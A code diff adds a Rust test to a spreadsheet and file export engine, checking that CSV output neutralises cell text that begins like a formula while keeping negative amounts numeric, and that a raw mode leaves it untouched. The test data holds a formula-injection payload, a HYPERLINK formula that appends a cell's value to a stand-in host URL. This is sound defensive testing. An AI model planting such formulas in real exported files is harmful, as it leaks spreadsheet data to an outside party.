@@ -1338,3 +1338,53 @@ fn a_sheet_longer_than_one_page_is_read_whole() {
     let loaded = stage_sources(&s, &r, &mut FakeTables { reads: 0 }, false).unwrap();
     assert_eq!(loaded[0].rows, 25_000, "every row of the sheet is staged");
 }
+
+#[test]
+fn csv_runs_mark_text_that_starts_like_a_formula() {
+    // A calculated column (or a shared file) yields text a spreadsheet
+    // would run; the amounts stay numbers (HDS-091 item 3, F54).
+    let f = fixture();
+    let s = session();
+    let r = recipe(
+        &f,
+        vec![
+            StepKind::Calculated {
+                name: "link".into(),
+                expression: "'=HYPERLINK(\"https://x.example/?\"&B2)'".into(),
+            },
+            StepKind::Calculated {
+                name: "neg".into(),
+                expression: "-amount".into(),
+            },
+        ],
+    );
+    let dest = f.root.join("formulas.csv");
+    let out = run_to_file(&s, &r, &dest, ExportFormat::Csv, false).unwrap();
+    assert!(out.written);
+    let text = std::fs::read_to_string(&dest).unwrap();
+    let first = text.lines().nth(1).unwrap();
+    assert!(
+        first.ends_with(",\"'=HYPERLINK(\"\"https://x.example/?\"\"&B2)\",-120.5"),
+        "{first}"
+    );
+
+    // Turned off, the text is written as it is.
+    let raw = f.root.join("raw.csv");
+    run_to_file_with(
+        &s,
+        &r,
+        &raw,
+        ExportFormat::Csv,
+        false,
+        hds_file_engine::export::ExportOptions::RAW,
+    )
+    .unwrap();
+    let text = std::fs::read_to_string(&raw).unwrap();
+    assert!(
+        text.lines()
+            .nth(1)
+            .unwrap()
+            .ends_with(",\"=HYPERLINK(\"\"https://x.example/?\"\"&B2)\",-120.5"),
+        "{text}"
+    );
+}
